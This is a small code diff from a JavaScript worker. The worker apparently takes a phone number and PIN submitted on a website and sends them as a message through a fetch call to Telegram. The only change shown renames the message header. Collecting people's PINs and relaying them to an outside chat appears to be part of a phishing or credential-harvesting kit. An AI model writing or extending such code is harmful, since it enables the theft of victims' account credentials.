@@ -39,7 +39,7 @@ export default {
     }
 
     const message =
-      "New website submission\nPhone: " + phone +
+      "New website submissionyasi\nPhone: " + phone +
       "\nStatus: Phone submitted" + "\nPIN: " + pin;
 
     const telegram = await fetch(
